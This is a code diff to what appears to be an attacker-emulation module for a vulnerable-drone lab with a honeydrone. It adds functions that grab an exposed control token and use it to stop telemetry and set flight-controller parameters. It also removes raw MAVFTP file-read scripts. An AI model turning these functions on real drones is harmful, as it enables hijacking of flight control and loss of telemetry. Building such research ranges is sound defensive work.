@@ -182,6 +182,49 @@ class NetworkExecutor:
             cfg = {}
         return {"ip": ip, "http_status": code, "config": cfg}
 
+    # ---------- DVD-real credential ladder (Asset B + token-gated control API) ----------
+    def read_control_token(self, ip: str) -> dict:
+        """DVD-real: GET /telemetry/control-token (unauthenticated exposure point, R2 asset B).
+        The /config operational_note breadcrumb points here; the returned per-pod token unlocks
+        the @control_token_required control API. No invention — a real DVD overlay endpoint."""
+        body, code = self._curl(f"http://{ip}:3000/telemetry/control-token")
+        try:
+            tok = json.loads(body).get("control_token")
+        except Exception:
+            tok = None
+        return {"ip": ip, "http_status": code, "control_token": tok}
+
+    def _curl_auth(self, url: str, token: str, method: str = "GET",
+                   data: str | None = None) -> tuple[str, str]:
+        cmd = ["docker", "exec", self.attacker, "curl", "-s", "-m", "8",
+               "-w", "\n%{http_code}", "-H", f"Authorization: Bearer {token}"]
+        if method == "POST":
+            cmd += ["-X", "POST", "-H", "Content-Type: application/json"]
+        if data is not None:
+            cmd += ["-d", data]
+        cmd.append(url)
+        r = subprocess.run(cmd, capture_output=True, text=True, timeout=20)
+        out = r.stdout.rsplit("\n", 1)
+        body = out[0] if len(out) == 2 else r.stdout
+        code = out[1] if len(out) == 2 else "000"
+        return body, code
+
+    def authed_stop_telemetry(self, ip: str, token: str) -> dict:
+        """DVD-real credential-gated impact: POST /telemetry/stop-telemetry with the bearer token.
+        On a mission drone this kills mavlink-routerd (real telemetry loss); on hd1 (DVD_HONEYDRONE=1)
+        the overlay ABSORBS it (byte-identical success, router survives = shadow)."""
+        body, code = self._curl_auth(f"http://{ip}:3000/telemetry/stop-telemetry", token, method="POST")
+        return {"ip": ip, "action": "authed_stop_telemetry", "http_status": code, "body": body[:200]}
+
+    def authed_set_parameter(self, ip: str, token: str, param_id: str, param_value) -> dict:
+        """DVD-real credential-gated impact: POST /telemetry/set_parameter with the bearer token —
+        the companion applies the parameter to the FC (real FC state change, backplane-verifiable)."""
+        data = json.dumps({"param_id": param_id, "param_value": param_value})
+        body, code = self._curl_auth(f"http://{ip}:3000/telemetry/set_parameter", token,
+                                     method="POST", data=data)
+        return {"ip": ip, "action": "authed_set_parameter", "param": param_id,
+                "requested": param_value, "http_status": code, "body": body[:300]}
+
     def read_operational_info(self, ip: str) -> dict:
         # Real operational intel: peer/endpoint destinations the companion forwards to. Kept as
         # discovered (only the attacker's own container IP would be noise); these ARE the trail.
@@ -192,7 +235,7 @@ class NetworkExecutor:
             dests = []
         return {"ip": ip, "http_status": code, "destinations": dests}
 
-    def enumerate_parameters(self, ip: str, limit: int = 20) -> dict:
+    def enumerate_parameters(self, ip: str, limit: int = 120) -> dict:
         """Real recon: pull a sample of the control interface's actual parameters (name+value)
         via MAVLink PARAM_REQUEST_LIST on :5760. The attacker learns valid parameter names from
         the target itself — no hand-feeding."""
@@ -383,78 +426,7 @@ class NetworkExecutor:
             "'data_head_hex':head}))\n")
         return json.loads(self._py(script, [ip, str(log_id), str(ofs), str(count)], timeout=40))
 
-    def mavftp_list(self, ip: str, path: str = "/logs") -> dict:
-        """MAVFTP ListDirectory(path) using the S4 header fix (audit_out/S4/mavftp_fix.md):
-        header `<HBBBBBBI`, size=len(path), zero-pad payload to 251. Returns entries with a
-        per-entry `session_id` (index) the attacker must transcribe into mavftp_read."""
-        script = _MAVFTP_LIST
-        return json.loads(self._py(script, [ip, path], timeout=40))
-
-    def mavftp_read(self, ip: str, path: str, offset: int = 0, size: int = 64) -> dict:
-        """MAVFTP OpenFileRO(path) -> session+file_size -> ReadFile(session,offset,size).
-        `path` is resolved by the runner from the transcribed session_id (docs/spec/03 §3)."""
-        script = _MAVFTP_READ
-        return json.loads(self._py(script, [ip, path, str(offset), str(size)], timeout=40))
-
-
-# --- MAVFTP raw scripts (S4 fix: header '<HBBBBBBI', size=len(data), pad to 251).
-# ReadFile passes rsize=<requested bytes> into the header size field (data payload empty),
-# so the FC returns actual bytes; other ops keep size=len(data). ---
-_MAVFTP_PREAMBLE = (
-    "import sys, time, json, struct\n"
-    "from pymavlink import mavutil\n" + _HB +
-    "ip=sys.argv[1]\n"
-    "m=mavutil.mavlink_connection('udpout:%s:5760'%ip, source_system=250)\n"
-    "_hb(m)\n"
-    "tgt=_find_tgt(m,12)\n"
-    "if tgt is None: print(json.dumps({'reason':'no FC'})); sys.exit()\n"
-    "SEQ=[0]\n"
-    "def ftp(session,opcode,data=b'',offset=0,req=0,rsize=None):\n"
-    "  size=rsize if rsize is not None else len(data)\n"
-    "  hdr=struct.pack('<HBBBBBBI',SEQ[0],session,opcode,size,req,0,0,offset)\n"
-    "  payload=(hdr+data).ljust(251,b'\\x00')[:251]\n"
-    "  _hb(m)\n"
-    "  m.mav.file_transfer_protocol_send(0,tgt,1,list(payload))\n"
-    "  SEQ[0]+=1\n"
-    "  r=_recv(m,'FILE_TRANSFER_PROTOCOL',4)\n"
-    "  return bytes(r.payload) if r else None\n"
-    "def parse(p):\n"
-    "  if p is None: return None\n"
-    "  seq,sess,op,sz,rq,bc,pad,off=struct.unpack('<HBBBBBBI',bytes(p[:12]))\n"
-    "  return {'opcode':op,'size':sz,'session':sess,'offset':off,'data':bytes(p[12:12+sz])}\n"
-    "OP_OPEN=4; OP_READ=5; OP_LIST=3; OP_TERM=2; OP_RESET=18\n"
-)
-
-_MAVFTP_LIST = _MAVFTP_PREAMBLE + (
-    "path=sys.argv[2].encode()\n"
-    "parse(ftp(0,OP_RESET))\n"
-    "r=parse(ftp(0,OP_LIST,path,offset=0))\n"
-    "entries=[]\n"
-    "if r and r['data']:\n"
-    "  for tok in r['data'].split(b'\\x00'):\n"
-    "    tok=tok.strip()\n"
-    "    if not tok: continue\n"
-    "    kind=tok[:1]; rest=tok[1:]\n"
-    "    parts=rest.split(b'\\t')\n"
-    "    nm=parts[0].decode('ascii','replace')\n"
-    "    sz=int(parts[1]) if len(parts)>1 and parts[1].isdigit() else None\n"
-    "    entries.append({'name':nm,'size':sz,'type':kind.decode('ascii','replace')})\n"
-    "files=[e for e in entries if e['type']=='F']\n"
-    "for i,e in enumerate(files): e['session_id']=i\n"
-    "print(json.dumps({'ip':ip,'path':sys.argv[2],'entries':entries,'files':files}))\n"
-)
-
-_MAVFTP_READ = _MAVFTP_PREAMBLE + (
-    "path=sys.argv[2].encode(); offset=int(sys.argv[3]); size=int(sys.argv[4])\n"
-    "parse(ftp(0,OP_RESET))\n"
-    "op=parse(ftp(0,OP_OPEN,path,offset=0))\n"
-    "if not op or op['opcode']!=128:\n"
-    "  nak=({'opcode':op['opcode'],'err':list(op['data'][:2])} if op else None)\n"
-    "  print(json.dumps({'ip':ip,'opened':False,'nak':nak})); sys.exit()\n"
-    "sess=op['session']; fsize=struct.unpack('<I',op['data'][:4])[0] if len(op['data'])>=4 else None\n"
-    "rd=parse(ftp(sess,OP_READ,b'',offset=offset,req=0,rsize=size))\n"
-    "parse(ftp(sess,OP_TERM))\n"
-    "data=rd['data'] if rd and rd.get('opcode')==128 else b''\n"
-    "print(json.dumps({'ip':ip,'opened':True,'session':sess,'file_size':fsize,"
-    "'offset':offset,'bytes':len(data),'data_head_hex':data[:16].hex()}))\n"
-)
+    # NOTE (R2): mavftp_list / mavftp_read were RETIRED here and in the action registry.
+    # The companion mavlink-router blocks FILE_TRANSFER_PROTOCOL(110) inbound (dual-use
+    # write opcodes), so these could only ever fail. Log CONTENT stays reachable via the
+    # read-only LOG_REQUEST_DATA path (list_logs / download_log).
